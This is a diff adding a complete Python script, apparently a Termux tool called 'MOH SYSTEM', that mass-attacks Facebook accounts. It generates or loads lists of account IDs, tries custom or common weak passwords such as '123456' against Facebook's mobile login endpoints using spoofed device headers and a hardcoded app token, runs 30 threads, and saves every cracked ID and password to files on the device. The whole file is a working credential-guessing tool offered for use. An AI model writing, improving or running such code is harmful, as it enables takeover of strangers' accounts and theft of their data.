@@ -1,0 +1,288 @@
+# -*- coding: utf-8 -*-
+# Coded by: Moha Al-Shalfawi (@m_oha_02)
+# MOH SYSTEM - ULTIMATE EDITION
+
+import os
+import re
+import time
+import uuid
+import hashlib
+import random
+import string
+import requests
+import sys
+import json
+import subprocess
+from concurrent.futures import ThreadPoolExecutor as tred
+
+# تثبيت المكتبات وتجهيز البيئة
+def setup():
+    modules = ['requests', 'bs4', 'rich']
+    for mod in modules:
+        try:
+            __import__(mod)
+        except ImportError:
+            os.system(f'pip install {mod} -q')
+
+setup()
+
+from requests.exceptions import ConnectionError
+requests.urllib3.disable_warnings()
+
+# تعريف الألوان - تم التأكد من وجود W و X
+W = '\x1b[1;37m' 
+R = '\x1b[38;5;196m'
+G = '\x1b[38;5;46m' 
+Y = '\x1b[38;5;220m'
+B = '\x1b[38;5;33m' 
+X = W
+
+loop = 0
+oks = []
+cps = []
+custom_pass = []
+
+def clear():
+    os.system('clear' if os.name != 'nt' else 'cls')
+
+def linex():
+    print(f'{R}━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━')
+
+def banner():
+    clear()
+    # إصلاح مشكلة فتح القناة: نستخدم محاولة هادئة (Silent Try)
+    try:
+        if os.path.exists('/usr/bin/termux-open-url'):
+            subprocess.run(["termux-open-url", "https://t.me/m_oha0_2b"], stderr=subprocess.DEVNULL)
+    except:
+        pass
+
+    print(f"""
+{G}███╗   ███╗ ██████╗ ██╗  ██╗
+{G}████╗ ████║██╔═══██╗██║  ██║
+{G}██╔████╔██║██║   ██║███████║
+{G}██║╚██╔╝██║██║   ██║██╔══██║
+{G}██║ ╚═╝ ██║╚██████╔╝██║  ██║
+{W}╚═╝     ╚═╝ ╚═════╝ ╚═╝  ╚═╝
+{R}━━━━━━━━━━━━━{W}({G} MOH SYSTEM {W}){R}━━━━━━━━━━━━━
+{B} AUTHOR   : {W}موحا الشلفاوي (Moha02)
+{B} STATUS   : {G}PREMIUM TOOL (M1 & M2)
+{R}━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━""")
+
+def android_ua():
+    latest_build = random.randint(6000, 9000)
+    return f"Mozilla/5.0 (Linux; Android {random.choice(['10','11','12','13'])}; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/139.0.{latest_build}.100 Safari/537.36"
+
+def menu():
+    banner()
+    print(f' {R}({W}1{R}){G} OLD ID CLONING')
+    print(f' {R}({W}2{R}){G} FILE CLONING (CUSTOM PASS)')
+    print(f' {R}({W}0{R}){G} EXIT')
+    linex()
+    ch = input(f' {R}({W}★{R}){G} CHOICE : {Y}')
+    if ch == '1': old_menu()
+    elif ch == '2': file_cloning()
+    else: exit()
+
+def file_cloning():
+    banner()
+    file_path = input(f' {R}({W}★{R}){G} ENTER FILE PATH : {Y}')
+    try:
+        user = []
+        with open(file_path, 'r') as f:
+            for line in f:
+                u = line.strip()
+                if u: user.append(u)
+        
+        if not user:
+            print(f'{R} [!] FILE EMPTY'); time.sleep(2); menu()
+            
+        linex()
+        p_limit = int(input(f' {R}({W}★{R}){G} HOW MANY PASSWORDS? : {Y}'))
+        custom_pass.clear()
+        for i in range(p_limit):
+            custom_pass.append(input(f' {R}({W}{i+1}{R}){G} PASS : {Y}'))
+            
+        start_crack(user)
+    except Exception as e:
+        print(f'{R} [!] ERROR: {e}'); time.sleep(2); menu()
+
+def start_crack(user):
+    banner()
+    print(f' {R}({W}1{R}){G} METHOD M1 | {R}({W}2{R}){G} METHOD M2')
+    linex()
+    m_choice = input(f' {R}({W}★{R}){G} SELECT METHOD : {Y}')
+    banner()
+    print(f' {R}({W}★{R}){G} TOTAL IDS : {Y}{len(user)}')
+    print(f' {R}({W}★{R}){G} PASSWORDS : {Y}{len(custom_pass)}')
+    linex()
+    
+    # استخدام نظام الـ Threads بشكل صحيح لضمان عدم توقف البرنامج
+    with tred(max_workers=30) as pool:
+        for uid in user:
+            if m_choice == '1':
+                pool.submit(login_m1, uid, custom_pass)
+            else:
+                pool.submit(login_m2, uid, custom_pass)
+    
+    print(f'\n{R}━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━')
+    print(f'{G} [+] DONE. OK: {len(oks)}')
+    input(f'{W} PRESS ENTER TO EXIT')
+    menu()
+def login_m1(uid, p_list):
+    """نظام الصيد الأول المطور - Graph API"""
+    global loop, oks, cps
+    # تحديث العداد في سطر واحد لضمان جمالية الواجهة
+    sys.stdout.write(f'\r\r{W}[{G}MOH-M1{W}] {loop}|{G}OK:{len(oks)}|{R}CP:{len(cps)}{W}'); sys.stdout.flush()
+    
+    for pw in p_list:
+        if len(pw) < 6: continue
+        session = requests.Session()
+        ua = android_ua()
+        
+        # بيانات الـ API المأخوذة من بروتوكول FB4A الرسمي
+        data = {
+            'adid': str(uuid.uuid4()),
+            'format': 'json',
+            'device_id': str(uuid.uuid4()),
+            'cpl': 'true',
+            'family_device_id': str(uuid.uuid4()),
+            'credentials_type': 'device_based_login_password',
+            'error_detail_type': 'button_with_disabled',
+            'source': 'device_based_login',
+            'email': str(uid).replace(" ", ""),
+            'password': str(pw),
+            'access_token': '350685531728|62f8ce9f74b12f84c123cc23437a4a32',
+            'generate_session_cookies': '1',
+            'meta_inf_fbmeta': '',
+            'advertiser_id': str(uuid.uuid4()),
+            'currently_logged_in_userid': '0',
+            'locale': 'en_US',
+            'client_country_code': 'US',
+            'method': 'auth.login',
+            'fb_api_req_friendly_name': 'authenticate',
+            'fb_api_caller_class': 'com.facebook.account.login.protocol.Fb4aAuthHandler',
+            'api_key': '882a8490361da98702bf97a021ddc14d'
+        }
+        
+        headers = {
+            'User-Agent': ua,
+            'Content-Type': 'application/x-www-form-urlencoded',
+            'Host': 'graph.facebook.com',
+            'X-FB-Net-HNI': str(random.randint(20000, 40000)),
+            'X-FB-SIM-HNI': str(random.randint(20000, 40000)),
+            'X-FB-Connection-Type': 'MOBILE.LTE',
+            'X-Tigon-Is-Retry': 'False',
+            'X-FB-Friendly-Name': 'authenticate',
+            'X-FB-HTTP-Engine': 'Liger',
+            'X-FB-Client-IP': 'True',
+            'X-FB-Server-Cluster': 'True'
+        }
+        
+        try:
+            url = 'https://b-graph.facebook.com/auth/login'
+            res = session.post(url, data=data, headers=headers).json()
+            
+            if 'session_key' in res:
+                print(f'\r\r{G} [MOH-OK] {uid} | {pw}{W}')
+                oks.append(uid)
+                with open('/sdcard/MOH-OK.txt', 'a') as f:
+                    f.write(f'{uid}|{pw}\n')
+                break
+            elif 'www.facebook.com' in res.get('error', {}).get('message', ''):
+                print(f'\r\r{Y} [MOH-CP] {uid} | {pw}{W}')
+                cps.append(uid)
+                with open('/sdcard/MOH-CP.txt', 'a') as f:
+                    f.write(f'{uid}|{pw}\n')
+                break
+        except:
+            pass
+            
+    loop += 1
+
+def login_m2(uid, p_list):
+    """نظام الصيد الثاني المطور - B-API"""
+    global loop, oks, cps
+    sys.stdout.write(f'\r\r{W}[{G}MOH-M2{W}] {loop}|{G}OK:{len(oks)}|{R}CP:{len(cps)}{W}'); sys.stdout.flush()
+    
+    for pw in p_list:
+        if len(pw) < 6: continue
+        try:
+            with requests.Session() as session:
+                ua = android_ua()
+                headers = {
+                    'x-fb-connection-bandwidth': str(random.randint(20000000, 30000000)),
+                    'x-fb-sim-hni': str(random.randint(20000, 40000)),
+                    'x-fb-net-hni': str(random.randint(20000, 40000)),
+                    'x-fb-connection-quality': 'EXCELLENT',
+                    'x-fb-connection-type': 'cell.CTRadioAccessTechnologyHSDPA',
+                    'user-agent': ua,
+                    'content-type': 'application/x-www-form-urlencoded',
+                    'x-fb-http-engine': 'Liger'
+                }
+                
+                base_url = "https://b-api.facebook.com/method/auth.login"
+                params = {
+                    'format': 'json',
+                    'email': str(uid).replace(" ", ""),
+                    'password': str(pw),
+                    'credentials_type': 'device_based_login_password',
+                    'generate_session_cookies': '1',
+                    'error_detail_type': 'button_with_disabled',
+                    'source': 'device_based_login',
+                    'method': 'GET',
+                    'locale': 'en_US',
+                    'client_country_code': 'US',
+                    'fb_api_req_friendly_name': 'authenticate',
+                    'access_token': '350685531728|62f8ce9f74b12f84c123cc23437a4a32'
+                }
+                
+                response = session.get(base_url, params=params, headers=headers).json()
+                
+                if 'session_key' in str(response):
+                    print(f'\r\r{G} [MOH-OK] {uid} | {pw}{W}')
+                    oks.append(uid)
+                    with open('/sdcard/MOH-OK.txt', 'a') as f:
+                        f.write(f"{uid}|{pw}\n")
+                    break
+                elif 'checkpoint' in str(response) or 'www.facebook.com' in str(response):
+                    print(f'\r\r{Y} [MOH-CP] {uid} | {pw}{W}')
+                    cps.append(uid)
+                    with open('/sdcard/MOH-CP.txt', 'a') as f:
+                        f.write(f"{uid}|{pw}\n")
+                    break
+        except:
+            pass
+    loop += 1
+
+def old_menu():
+    """قائمة الصيد العشوائي القديم"""
+    banner()
+    print(f' {R}({W}A{R}){G} 2009-2010 SERIES (100000...)')
+    print(f' {R}({W}B{R}){G} 2011-2012 SERIES (100001...)')
+    linex()
+    opt = input(f' {R}({W}★{R}){G} SELECT : {Y}').upper()
+    limit = int(input(f' {R}({W}★{R}){G} LIMIT : {Y}'))
+    
+    prefix = '100000' if opt == 'A' else '100001'
+    user = []
+    for _ in range(limit):
+        user.append(prefix + ''.join(random.choices(string.digits, k=9)))
+    
+    # باسووردات تلقائية للصيد العشوائي
+    global custom_pass
+    custom_pass = ['123456', '1234567', '12345678', '112233', '1122334455']
+    start_crack(user)
+
+if __name__ == '__main__':
+    # التأكد من مسار التخزين
+    if not os.path.exists('/sdcard'):
+        os.system('termux-setup-storage')
+    try:
+        menu()
+    except KeyboardInterrupt:
+        exit(f'\n{R} [!] STOPPED{W}')
+    except Exception as e:
+        exit(f'\n{R} [!] ERROR: {e}{W}')
+
+# END OF SCRIPT - MOH SYSTEM
